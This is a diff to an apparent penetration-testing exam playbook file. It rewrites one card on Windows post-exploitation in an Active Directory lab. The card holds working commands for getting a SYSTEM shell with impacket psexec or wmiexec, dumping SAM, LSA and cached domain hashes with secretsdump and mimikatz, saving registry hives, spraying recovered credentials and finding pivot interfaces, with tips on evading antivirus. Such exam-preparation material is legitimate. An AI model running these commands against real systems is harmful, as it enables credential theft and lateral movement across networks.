@@ -21213,24 +21213,24 @@
  {
   "id": "v3-sa-postwin",
   "phase": "AD Set: Windows Post-Exploitation",
-  "title": "Windows post-exploit — dump creds, check domain, pivot",
-  "description": "After getting SYSTEM/admin on a Windows box in the AD set: dump local hashes, grab stored creds, find domain info, then move laterally. Every credential goes into Loot.",
+  "title": "Windows post-exploit — shell, flag, dump, pivot",
+  "description": "On the AD set you arrive with a credential, not a shell. The order is fixed by what a revert destroys and what each step needs: shell, then flag, then every credential store, then the network position. A domain user is authenticated as DOMAIN/user; the ./ form is for LOCAL accounts only and is the fallback, not the default, here.",
   "commands": [
    {
-    "cmd": "impacket-secretsdump ./user:'password'@$IP",
-    "explanation": "SAM, LSA and cached domain credentials in one pass. The ./ prefix means local authentication, not domain"
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "Step one: a SYSTEM shell with the credential you hold. Everything below is run from or needs this. If psexec is caught, impacket-wmiexec in the fallbacks does the same job with less noise"
    },
    {
-    "cmd": "cmdkey /list",
-    "explanation": "[WIN] Stored credentials from Credential Manager, which sometimes hold a plaintext domain password"
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "explanation": "Step two, in that shell, before anything else: flag, whoami, hostname and the IP in one frame. A revert takes it with it"
    },
    {
-    "cmd": "systeminfo | findstr /i \"domain\"",
-    "explanation": "[WIN] The deciding question: WORKGROUP means standalone, anything else means you are in the AD workflow"
+    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "Step three: SAM, LSA secrets and the DCC2 cache in one remote pass - no mimikatz on disk, nothing for AV to catch. The _SC_ entries are service-account passwords in cleartext"
    },
    {
-    "cmd": "nltest /dsgetdc:domain.local",
-    "explanation": "[WIN] Confirms the domain is real and names the DC. An error here contradicts a domain-looking systeminfo line"
+    "cmd": "ipconfig /all & route print & netstat -ano | findstr LISTENING",
+    "explanation": "Step four: does this host reach a subnet the last one did not. A second NIC is the pivot, and it is the thing you wish you had checked before moving on"
    }
   ],
   "links": [
@@ -21268,7 +21268,7 @@
    }
   ],
   "kind": "check",
-  "objective": "Harvest every credential a compromised Windows host holds, and establish whether it is domain-joined so you know which workflow you are in.",
+  "objective": "You hold a credential that is local admin on this host. Turn it into a SYSTEM shell first, because the flag must be read from an interactive shell and the dump is richer from SYSTEM - then take every credential the host holds and see what it reaches.",
   "env": "either",
   "prereqs": [
    {
@@ -21289,51 +21289,54 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Hashes, stored credentials or a plaintext recovered - spray each, mark owned, re-query the path to Domain Admins. Record it in Evidence."
+    "when": "Shell taken, flag captured and screenshotted, hashes or a plaintext recovered. Record it in Evidence, then: spray every one of them across the set - a local admin hash on one member server is frequently the local admin on the next."
    },
    {
     "set": "done_none",
-    "when": "Dump ran, Credential Manager empty, nothing reusable - a real result; this host's value is its network position, not its secrets."
+    "when": "Shell and flag done; the dump ran and nothing reusable came out, and no second interface - this host’s value was its flag and its position. COMPLETE."
    },
    {
     "set": "review",
-    "when": "Dump partial, or mimikatz was blocked and you have not yet tried the remote dump or the saved-hive route."
+    "when": "The credential gives a shell but not SYSTEM - evil-winrm works, psexec does not. Flag still scores; escalate on this host before the dump. Come back after."
    },
    {
     "set": "blocked",
-    "when": "Access denied - you are not admin or not elevated on this host. Escalate before returning to this card. Note what is missing, and come back when you have it."
+    "when": "Access denied everywhere - the credential is not admin here, or UAC remote restrictions are filtering a local account. Note what is missing, and come back when you have it."
    }
   ],
   "alternatives": [
    {
-    "cmd": "impacket-psexec ./user:'password'@$IP",
-    "explanation": "SYSTEM shell with the local credential - this is how you get the elevated context the mimikatz commands need"
+    "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "WHEN psexec is caught or the ADMIN$ write fails: same SYSTEM-level execution over WMI, no service binary dropped"
    },
    {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
-    "explanation": "[WIN · mimikatz] In-memory credentials: NT hashes, Credential Manager plaintext and wdigest where it is enabled",
-    "note": "Needs SeDebugPrivilege, which a local admin has from an elevated prompt. Reads LSASS, so this is the command AV blocks most often."
+    "cmd": "impacket-secretsdump ./'<USER>':'<PASS>'@$IP",
+    "explanation": "WHEN the credential is a LOCAL account, not a domain one: ./ selects local authentication"
    },
    {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"lsadump::sam\" \"exit\"",
-    "explanation": "[WIN · mimikatz] Local SAM hashes read directly from the hive",
-    "note": "Needs SYSTEM, because the SAM hive is locked by the OS. Get SYSTEM first, or use the remote dump and hive routes instead."
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"sekurlsa::tickets\" \"exit\"",
+    "explanation": "WHEN you want what the remote dump cannot see: in-memory plaintext, wdigest and Kerberos tickets for every logged-on session. Reads LSASS, so this is the one AV blocks",
+    "env": "windows"
    },
    {
-    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM sys.bak",
-    "explanation": "[WIN] Save the hives on the target and extract them on Kali - the offline route when mimikatz cannot run",
-    "note": "Needs an elevated shell. These two hives give you the SAM; add the SECURITY hive if you also want LSA secrets."
+    "cmd": "reg save HKLM\\SAM sam.bak & reg save HKLM\\SYSTEM sys.bak & reg save HKLM\\SECURITY sec.bak",
+    "explanation": "WHEN the remote dump is refused: save the hives from the SYSTEM shell and run secretsdump -sam -system -security LOCAL on Kali",
+    "env": "windows"
    },
    {
-    "cmd": "evil-winrm -i $IP -u 'user' -p 'password'",
-    "explanation": "WinRM shell in the user's own context, for browsing files and running PowerShell"
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "WHEN the credential is NOT local admin: a shell in the user’s own context for browsing and PowerShell, with upload and download built in"
    },
    {
-    "cmd": "xfreerdp /v:$IP /u:user /p:'password' /cert-ignore /clipboard",
-    "explanation": "RDP for a desktop session, when you need to see the host rather than script it"
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /d:'<DOMAIN>' /cert:ignore /dynamic-resolution +clipboard",
+    "explanation": "WHEN you need to see the desktop rather than script it. Needs Remote Desktop Users or admin"
+   },
+   {
+    "cmd": "cmdkey /list & systeminfo | findstr /i \"domain\" & nltest /dsgetdc:<DOMAIN>",
+    "explanation": "Stored Credential Manager entries, and confirmation of which domain and DC this host answers to"
    }
   ],
-  "install": "mimikatz is not installed on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when the mimikatz package is installed.",
+  "install": "mimikatz is not on the target - transfer mimikatz.exe yourself from /usr/share/windows-resources/mimikatz. The primary route needs nothing on the target at all.",
   "seeAlso": [
    {
     "id": "v3-sa-postwin-standalone",
